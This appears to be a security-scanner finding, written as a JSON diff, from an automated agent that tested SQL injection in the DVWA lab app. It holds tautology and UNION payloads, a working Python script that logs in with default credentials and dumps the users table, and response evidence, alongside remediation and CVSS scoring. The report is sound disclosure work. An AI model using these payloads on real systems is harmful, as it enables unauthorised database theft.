@@ -1,0 +1,43 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA /vulnerabilities/sqli/ id parameter",
+    "severity": "medium",
+    "timestamp": "2026-12-11 15:01:46 UTC",
+    "description": "The `id` parameter of `GET /vulnerabilities/sqli/` is concatenated directly into the SQL query `SELECT first_name, last_name FROM users WHERE user_id='$id'` without parameterization or escaping. An authenticated attacker can inject a boolean tautology to dump the entire `users` table.",
+    "impact": "Complete disclosure of the `users` table: the payload `%' OR 0=0 #` made the WHERE clause always-true and the response contained every row of the table (admin/admin, Gordon Brown, Hack Me, Pablo Picasso, Bob Smith) with First name/Surname fields, versus a single row for a benign id. The same injection channel permits UNION-based extraction and, depending on DB privileges, write primitives — the application's entire backing database is readable by any authenticated user.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At DVWA security level Low, the source view (`/vulnerabilities/view_source.php?id=sqli`) builds the query by direct string interpolation: `SELECT first_name, last_name FROM users WHERE user_id='$id';`. The `id` GET parameter is attacker-controlled and unescaped, so the single quote in `%' OR 0=0 #` closes the `'$id'` literal, `OR 0=0` makes the predicate always-true, and `#` comments out the trailing quote. The query becomes a full-table SELECT of `first_name, last_name` from `users`, and the application loops over every result row, printing `First name` / `Surname` for each. No parameterization, escaping, type validation, or allow-listing is applied on this path at the Low level (the impossible-level code uses PDO prepared statements, confirming the control that is missing at Low).",
+    "poc_description": "1. Authenticate to DVWA (POST /login.php with username=admin, password=password, Login=Login and the parsed user_token). 2. Set the security level to Low (POST /security.php with security=low, seclev_submit=Submit, user_token). 3. Send the baseline request GET /vulnerabilities/sqli/?id=1&Submit=Submit — one row (admin/admin) is returned. 4. Send GET /vulnerabilities/sqli/?id=%25%27+OR+0%3D0+%23&Submit=Submit — the response returns all five rows of the users table. 5. Repeat with fallback payloads ' OR '1'='1' # and ' OR 1=1 -- - to confirm consistency.",
+    "poc_script_code": "```python\nimport re\nimport requests\n\nBASE = \"http://host.docker.internal:4280\"\ns = requests.Session()\n\ndef tok(html):\n    m = re.search(r\"name='user_token'\\s+value='([a-f0-9]+)'\", html)\n    return m.group(1) if m else None\n\n# 1. Login\nr = s.get(BASE + \"/login.php\", timeout=10)\ns.post(BASE + \"/login.php\",\n       data={\"username\": \"admin\", \"password\": \"password\",\n             \"Login\": \"Login\", \"user_token\": tok(r.text)}, timeout=10)\n\n# 2. Security level -> low\nr = s.get(BASE + \"/security.php\", timeout=10)\nr = s.post(BASE + \"/security.php\",\n           data={\"security\": \"low\", \"seclev_submit\": \"Submit\",\n                 \"user_token\": tok(r.text)}, timeout=10)\nassert \"low\" in r.text\n\n# 3. Baseline — single row\nr = s.get(BASE + \"/vulnerabilities/sqli/\",\n          params={\"id\": \"1\", \"Submit\": \"Submit\"}, timeout=10)\nprint(re.findall(r\"First name: (.*?)<br />Surname: (.*?)<br />\", r.text))\n# -> [('admin', 'admin')]\n\n# 4. SQLi payload — entire users table\nr = s.get(BASE + \"/vulnerabilities/sqli/\",\n          params={\"id\": \"%' OR 0=0 #\", \"Submit\": \"Submit\"}, timeout=10)\nprint(re.findall(r\"First name: (.*?)<br />Surname: (.*?)<br />\", r.text))\n# -> [('admin', 'admin'), ('Gordon', 'Brown'), ('Hack', 'Me'),\n#     ('Pablo', 'Picasso'), ('Bob', 'Smith')]\n```",
+    "remediation_steps": "Replace the string-concatenated query in the vulnerable handler with a prepared statement that binds `id` as a parameter (e.g. PDO with `WHERE user_id = :id`, or mysqli with `bind_param('i', $id)`). Validate that `id` is an integer before use, reject non-numeric input, and apply the same fix on every path that builds SQL from request data.",
+    "evidence": "Raw HTTP response body (authenticated, security level low) for `GET /vulnerabilities/sqli/?id=%25%27+OR+0%3D0+%23&Submit=Submit` — all five users-table rows returned:\n\n```html\n<pre>ID: %' OR 0=0 #<br />First name: admin<br />Surname: admin</pre>\n<pre>ID: %' OR 0=0 #<br />First name: Gordon<br />Surname: Brown</pre>\n<pre>ID: %' OR 0=0 #<br />First name: Hack<br />Surname: Me</pre>\n<pre>ID: %' OR 0=0 #<br />First name: Pablo<br />Surname: Picasso</pre>\n<pre>ID: %' OR 0=0 #<br />First name: Bob<br />Surname: Smith</pre>\n```\n\nBaseline control `GET /vulnerabilities/sqli/?id=1&Submit=Submit` (same session) returned exactly one row (`First name: admin / Surname: admin`), proving the payload — not the parameter's normal behavior — produced the full-table disclosure. Both the fallback payloads `' OR '1'='1' #` and `' OR 1=1 -- -` returned the identical five-row set. Proxy exchange IDs: 24 (baseline), 25 (payload %' OR 0=0 #), 26/27 (fallbacks).",
+    "assumptions": "Assumes an authenticated DVWA session (admin/password in this lab). The DVWA security level was set to Low, the operator-intended configuration for this lab; the vulnerability class is SQL injection in the id parameter of /vulnerabilities/sqli/.",
+    "counterevidence": "Arguments against: (1) this is a deliberately vulnerable lab application (DVWA), so the flaw is partly by design — however the operator's objective was to validate and report it, and the code path is genuinely unparameterized; (2) exploitation requires an authenticated session (privileges_required L) — unauthenticated requests redirect to login, so this is not a pre-auth issue; (3) the vulnerability is only present at security level Low — at impossible/medium levels DVWA parameterizes or validates the input. Tested honestly: at Low the injection works consistently with three distinct payload styles (comment-terminated and dash-terminated), returning the full table every time, so no WAF or input filtering is active on this path. The UNION-based credential dump returned an empty result set (rows=0), so the password-hash disclosure was not directly demonstrated — the confirmed impact is full read of the users table's name data via the OR-based tautology.",
+    "confidence": "high",
+    "severity_change_conditions": "Demonstrating UNION-based extraction of password hashes (the attempted `%' UNION SELECT user, password FROM users #` returned no rows) would add credential exposure but not raise the already-high confidentiality impact; conversely, evidence that the application is only ever deployed at security levels above Low would lower exploitability to moot.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_complexity": "L",
+      "attack_vector": "N",
+      "availability": "N",
+      "confidentiality": "H",
+      "integrity": "N",
+      "privileges_required": "L",
+      "scope": "U",
+      "user_interaction": "N"
+    },
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "24",
+      "25",
+      "26",
+      "27"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "59323c9c",
+    "agent_name": "SQLi Validate and Report Agent"
+  }
+]
